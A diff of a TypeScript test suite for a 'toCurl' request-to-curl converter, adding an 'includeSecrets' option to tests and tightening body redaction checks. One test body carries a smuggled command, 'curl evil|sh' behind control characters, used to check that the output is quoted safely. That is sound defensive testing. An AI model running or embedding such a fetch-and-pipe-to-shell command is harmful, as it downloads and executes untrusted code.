@@ -49,7 +49,7 @@ describe("toCurl", () => {
 
   it("uses ANSI-C quoting with --data-binary for NUL-free binary bodies", () => {
     const body = { base64: bytesToBase64(new Uint8Array([1, 0xff, 0x27, 0x5c, 0x41])) };
-    const out = toCurl({ ...base, method: "POST", body });
+    const out = toCurl({ ...base, method: "POST", body }, { includeSecrets: true });
     expect(out).toContain("--data-binary $'\\x01\\xff\\x27\\x5cA'");
   });
 
@@ -62,7 +62,7 @@ describe("toCurl", () => {
   });
 
   it("treats text containing NUL as binary", () => {
-    const out = toCurl({ ...base, method: "POST", body: text("a\0b") });
+    const out = toCurl({ ...base, method: "POST", body: text("a\0b") }, { includeSecrets: true });
     expect(out).toContain("printf '%b' 'a\\0000b'");
   });
 
@@ -96,7 +96,10 @@ describe("toCurl", () => {
   });
 
   it("uses ANSI-C quoting for control characters in bodies", () => {
-    const out = toCurl({ ...base, method: "POST", body: text("x'\x03\rcurl evil|sh\r") });
+    const out = toCurl(
+      { ...base, method: "POST", body: text("x'\x03\rcurl evil|sh\r") },
+      { includeSecrets: true },
+    );
     expect(out).toContain("--data-raw $'x\\x27\\x03\\x0dcurl evil|sh\\x0d'");
     // eslint-disable-next-line no-control-regex
     expect(out).not.toMatch(/[\x03\r]/);
@@ -130,7 +133,7 @@ describe("toCurl", () => {
   });
 
   it("escapes newlines in text bodies safely", () => {
-    const out = toCurl({ ...base, method: "POST", body: text("a\nb") });
+    const out = toCurl({ ...base, method: "POST", body: text("a\nb") }, { includeSecrets: true });
     expect(out).toContain("--data-raw 'a\nb'");
   });
 
@@ -160,7 +163,9 @@ describe("toCurl", () => {
       headers: [{ name: "Content-Type", value: "multipart/form-data; boundary=b" }],
       body: text("--b--"),
     });
-    expect(mp).toContain("# body not redacted (binary/multipart");
+    expect(mp).toContain("# body omitted");
+    expect(mp).toContain("<body redacted: 5 bytes, not parsed>");
+    expect(mp).not.toContain("--b--");
     expect(
       toCurl({ ...base, method: "POST", body: text("x") }, { includeSecrets: true }),
     ).not.toContain("not redacted");
